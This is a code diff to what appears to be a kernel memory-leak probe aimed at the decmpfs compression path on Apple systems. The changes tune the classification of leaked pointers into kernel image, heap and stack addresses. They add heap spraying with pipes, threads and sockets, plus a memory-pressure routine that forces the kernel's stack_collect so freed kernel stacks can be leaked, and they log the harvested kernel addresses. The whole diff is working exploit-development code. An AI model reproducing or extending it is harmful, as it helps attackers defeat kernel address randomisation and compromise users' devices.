@@ -69,9 +69,9 @@ static int DecPtrClass(uint64_t q) {
     uint32_t hi = (uint32_t)((q >> 32) & 0xffff);
     if (hi < 0xffdc || hi > 0xfffb) return 0;
     if (q == ~0ULL) return 0;
-    if (hi <= 0xfff3) return 1;
-    if (hi < 0xfff0) return 2;
-    return 3;
+    if (hi <= 0xffef) return 2;   /* heap / kernel stacks */
+    if (hi <= 0xfff3) return 1;   /* img / LOW_GLOBALS */
+    return 3;                     /* other kernel VA */
 }
 
 static int DecCountMarker(const uint8_t *p, size_t n) {
@@ -227,6 +227,15 @@ static int SprayPipeCall(void) { return SprayPipes(8); }
 static int SprayThreadCall(void) { return SprayThreads(128); }
 static int SpraySocketCall(void) { return SpraySockets(8); }
 
+// Force the pageout-GC thread to wake (it is the only caller of stack_collect).
+static void DecPressure(size_t mb) {
+    size_t sz = mb * 1024 * 1024;
+    uint8_t *q = mmap(NULL, sz, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
+    if (q == MAP_FAILED) return;
+    for (size_t i = 0; i < sz; i += 4096) q[i] = (uint8_t)(i >> 12);
+    munmap(q, sz);
+}
+
 // ---------------- entry -----------------------------------------------------
 
 void ProbeDecmpfs(void) {
@@ -266,29 +275,53 @@ void ProbeDecmpfs(void) {
     DecStats st; memset(&st, 0, sizeof st);
 
     // p0: baseline
-    DecRoundsPlain("p0", m, 16, docs, &st);
+    DecRoundsPlain("p0", m, 8, docs, &st);
     [[ProbeLog shared] log:@"decmpfs: phase p0 done kva=%llu img=%llu heap=%llu mk=%llu saved=%d",
         (unsigned long long)st.kva, (unsigned long long)st.img, (unsigned long long)st.heap,
         (unsigned long long)st.marker, st.saved];
     memset(&st, 0, sizeof st);
 
-    // p1: lockstep pipe-marker (kmem pages with PIPEMK01, freed on close)
-    DecRoundsLockstep("p1", m, 24, docs, &st, SprayPipeCall);
+    // p1: pipe marker lockstep (pipeline calibration)
+    DecRoundsLockstep("p1", m, 12, docs, &st, SprayPipeCall);
     [[ProbeLog shared] log:@"decmpfs: phase p1 done kva=%llu img=%llu heap=%llu mk=%llu saved=%d",
         (unsigned long long)st.kva, (unsigned long long)st.img, (unsigned long long)st.heap,
         (unsigned long long)st.marker, st.saved];
     memset(&st, 0, sizeof st);
 
-    // p2: lockstep thread stacks (128 threads/round, join -> stack_collect)
-    DecRoundsLockstep("p2", m, 16, docs, &st, SprayThreadCall);
+    // p2: thread churn, sleep, then leak (stack pages only reach the free
+    // list via stack_collect, which vm_pageout's GC thread calls)
+    for (int rep = 0; rep < 2; rep++) {
+        int got = SprayThreads(256);
+        [[ProbeLog shared] log:@"decmpfs: p2 rep=%d threads=%d, sleep 2s", rep, got];
+        usleep(2000000);
+        DecRoundsPlain("p2", m, 8, docs, &st);
+    }
     [[ProbeLog shared] log:@"decmpfs: phase p2 done kva=%llu img=%llu heap=%llu mk=%llu saved=%d",
         (unsigned long long)st.kva, (unsigned long long)st.img, (unsigned long long)st.heap,
         (unsigned long long)st.marker, st.saved];
     memset(&st, 0, sizeof st);
 
-    // p3: lockstep socket send buffers (mbuf kmem)
-    DecRoundsLockstep("p3", m, 16, docs, &st, SpraySocketCall);
+    // p3: memory pressure (wake pageout GC -> stack_collect), then leak
+    for (int rep = 0; rep < 2; rep++) {
+        DecPressure(256);
+        [[ProbeLog shared] log:@"decmpfs: p3 rep=%d pressure 256MB done", rep];
+        usleep(500000);
+        DecRoundsPlain("p3", m, 8, docs, &st);
+    }
     [[ProbeLog shared] log:@"decmpfs: phase p3 done kva=%llu img=%llu heap=%llu mk=%llu saved=%d",
+        (unsigned long long)st.kva, (unsigned long long)st.img, (unsigned long long)st.heap,
+        (unsigned long long)st.marker, st.saved];
+    memset(&st, 0, sizeof st);
+
+    // p4: threads + pressure combo
+    for (int rep = 0; rep < 2; rep++) {
+        (void)SprayThreads(256);
+        DecPressure(256);
+        [[ProbeLog shared] log:@"decmpfs: p4 rep=%d threads+pressure done", rep];
+        usleep(1500000);
+        DecRoundsPlain("p4", m, 8, docs, &st);
+    }
+    [[ProbeLog shared] log:@"decmpfs: phase p4 done kva=%llu img=%llu heap=%llu mk=%llu saved=%d",
         (unsigned long long)st.kva, (unsigned long long)st.img, (unsigned long long)st.heap,
         (unsigned long long)st.marker, st.saved];
 
